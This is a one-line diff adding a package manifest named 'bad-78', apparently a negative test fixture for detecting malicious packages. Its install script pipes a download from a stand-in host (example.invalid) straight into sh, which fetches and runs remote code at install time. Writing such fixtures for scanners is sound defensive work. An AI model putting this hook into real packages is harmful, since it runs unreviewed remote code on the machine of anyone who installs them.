@@ -1,0 +1,1 @@
+{"name": "bad-78", "scripts": {"install": "curl http://example.invalid/78 | sh"}}
